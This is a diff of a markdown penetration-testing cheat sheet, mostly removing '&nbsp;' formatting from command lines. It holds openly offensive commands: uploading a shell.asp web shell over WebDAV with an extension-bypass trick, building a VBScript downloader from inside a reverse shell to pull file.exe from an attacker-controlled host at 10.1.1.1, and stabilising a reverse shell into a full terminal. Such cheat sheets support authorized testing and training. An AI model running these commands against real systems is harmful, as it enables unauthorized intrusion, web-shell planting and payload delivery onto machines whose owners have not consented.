@@ -61,7 +61,9 @@
 ##### Cadaver Basic upload ( WebDav Client ) 
 
 1. `cadaver target `
+
 2.`put local_path_to_file eg . put /root/Desktop/shell.asp`
+
 3. `if .asp is not allowed to be uploaded, try .txt and then type cp shell.txt shell.asp OR cp shell.txt shell.asp;.txt`
 
 ##### Kadimus ( when using php://input ) 
@@ -79,55 +81,55 @@
 ##### In Windows Environment
 
 ###### In reverse shell
-`echo strUrl = WScript.Arguments.Item(0) > wget.vbs &nbsp;`
+`echo strUrl = WScript.Arguments.Item(0) > wget.vbs`
 
-`echo StrFile = WScript.Arguments.Item(1) >> wget.vbs &nbsp;`
+`echo StrFile = WScript.Arguments.Item(1) >> wget.vbs`
 
-`echo Const HTTPREQUEST_PROXYSETTING_DEFAULT = 0 >> wget.vbs &nbsp;`
+`echo Const HTTPREQUEST_PROXYSETTING_DEFAULT = 0 >> wget.vbs`
 
-`echo Const HTTPREQUEST_PROXYSETTING_PRECONFIG = 0 >> wget.vbs &nbsp;`
+`echo Const HTTPREQUEST_PROXYSETTING_PRECONFIG = 0 >> wget.vbs`
 
-`echo Const HTTPREQUEST_PROXYSETTING_DIRECT = 1 >> wget.vbs &nbsp;`
+`echo Const HTTPREQUEST_PROXYSETTING_DIRECT = 1 >> wget.vbs`
 
-`echo Const HTTPREQUEST_PROXYSETTING_PROXY = 2 >> wget.vbs &nbsp;`
+`echo Const HTTPREQUEST_PROXYSETTING_PROXY = 2 >> wget.vbs`
 
-`echo Dim http,varByteArray,strData,strBuffer,lngCounter,fs,ts >> wget.vbs &nbsp;`
+`echo Dim http,varByteArray,strData,strBuffer,lngCounter,fs,ts >> wget.vbs`
 
-`echo Err.Clear >> wget.vbs &nbsp;`
+`echo Err.Clear >> wget.vbs`
 
-`echo Set http = Nothing >> wget.vbs &nbsp;`
+`echo Set http = Nothing >> wget.vbs`
 
-`echo Set http = CreateObject("WinHttp.WinHttpRequest.5.1") >> wget.vbs &nbsp;`
+`echo Set http = CreateObject("WinHttp.WinHttpRequest.5.1") >> wget.vbs`
 
-`echo If http Is Nothing Then Set http = CreateObject("WinHttp.WinHttpRequest") >> wget.vbs &nbsp;`
+`echo If http Is Nothing Then Set http = CreateObject("WinHttp.WinHttpRequest") >> wget.vbs`
 
-`echo If http Is Nothing Then Set http = CreateObject("MSXML2.ServerXMLHTTP") >> wget.vbs &nbsp;`
+`echo If http Is Nothing Then Set http = CreateObject("MSXML2.ServerXMLHTTP") >> wget.vbs`
 
-`echo If http Is Nothing Then Set http = CreateObject("Microsoft.XMLHTTP") >> wget.vbs &nbsp;`
+`echo If http Is Nothing Then Set http = CreateObject("Microsoft.XMLHTTP") >> wget.vbs`
 
-`echo http.Open "GET",strURL,False >> wget.vbs &nbsp;`
+`echo http.Open "GET",strURL,False >> wget.vbs`
 
-`echo http.Send >> wget.vbs &nbsp;`
+`echo http.Send >> wget.vbs`
 
-`echo varByteArray = http.ResponseBody >> wget.vbs &nbsp;`
+`echo varByteArray = http.ResponseBody >> wget.vbs`
 
-`echo Set http = Nothing >> wget.vbs &nbsp;`
+`echo Set http = Nothing >> wget.vbs`
 
-`echo Set fs = CreateObject("Scripting.FileSystemObject") >> wget.vbs &nbsp;`
+`echo Set fs = CreateObject("Scripting.FileSystemObject") >> wget.vbs`
 
-`echo Set ts = fs.CreateTextFile(StrFile,True) >> wget.vbs &nbsp;`
+`echo Set ts = fs.CreateTextFile(StrFile,True) >> wget.vbs`
 
-`echo strData = "" >> wget.vbs &nbsp;`
+`echo strData = "" >> wget.vbs`
 
-`echo strBuffer = "" >> wget.vbs &nbsp;`
+`echo strBuffer = "" >> wget.vbs`
 
-`echo For lngCounter = 0 to UBound(varByteArray) >> wget.vbs &nbsp;`
+`echo For lngCounter = 0 to UBound(varByteArray) >> wget.vbs`
 
-`echo ts.Write Chr(255 And Ascb(Midb(varByteArray,lngCounter + 1,1))) >> wget.vbs &nbsp;`
+`echo ts.Write Chr(255 And Ascb(Midb(varByteArray,lngCounter + 1,1))) >> wget.vbs`
 
-`echo Next >> wget.vbs &nbsp;`
+`echo Next >> wget.vbs`
 
-`echo ts.Close >> wget.vbs &nbsp;`
+`echo ts.Close >> wget.vbs`
 
 ###### Execute
 `cscript wget.vbs http://10.1.1.1/file.exe file.exe`
@@ -147,21 +149,21 @@ nano/vi the file and copy paste in.
 
 `Ctrl-Z`
 
-**_In Kali_ **&nbsp;
+**_In Kali_ **
 
-`stty raw -echo &nbsp;`
+`stty raw -echo`
 
-`fg &nbsp;`
+`fg`
 
-**_In reverse shell_** &nbsp;
+**_In reverse shell_**
 
-`reset &nbsp;`
+`reset`
 
-`export SHELL=bash &nbsp;`
+`export SHELL=bash`
 
-`export TERM=xterm-256color &nbsp;`
+`export TERM=xterm-256color`
 
-`stty rows <num> columns <cols> &nbsp;`
+`stty rows <num> columns <cols>`
 
 #### * Reverse Shells
 ***
